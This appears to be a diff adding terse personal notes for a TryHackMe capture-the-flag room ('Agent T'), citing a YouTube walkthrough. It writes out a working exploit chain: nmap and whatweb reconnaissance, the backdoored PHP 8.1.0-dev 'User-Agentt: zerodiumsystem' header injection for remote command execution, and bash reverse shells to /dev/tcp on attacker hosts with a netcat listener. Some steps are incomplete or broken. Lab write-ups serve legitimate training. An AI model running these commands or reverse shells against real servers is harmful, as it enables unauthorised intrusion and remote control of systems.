@@ -1,0 +1,28 @@
+THM Agent T: 
+------------------------------------
+1. nmap -sV -Pn
+i. If THM's "AttackBox" is an active VM, then 
+   execute the "cat '~/CTF/THM/AgentT/scan.txt';" Linux/Unix Command
+2. cd ~/CTF/THM/AgentT/
+3. whatweb http://<AttackBoxIP>
+- Tells you JQuery/JS/HTML5 
+"Script, Title [Admin Dashboard], 
+X-Powered-By[PHP/8.1.0-dev], X-UA-Compatible[IE=edge]"
+
+4. curl http://<AttackBoxIP> -H "User-Agentt: zerodiumsystem("hostname");"
+
+3f8655e43931
+...
+
+5. Have 2 open terminals for a Linux Environment connected to such 
+a. nc -nlvp 9001
+b. curl http://<AttackBoxIP> -H "User-Agentt: zerodiumsystem("bash -c '/bin/bash' -i >& /dev/tcp/<AttackerIPv4; e.g. 10.10.44.64>/9001 0>&1");"
+c. Using Burp Suite, 
+
+6. Using Linux/Unix Terminal from (5a.), root access, use 
+
+"find flag.txt" | grep "flag{" command...
+
+bash -i >& /dev/tcp/10.10.166.248/8080 0>&1
+
+Source: https://www.youtube.com/watch?v=VQJjEWbuHg4
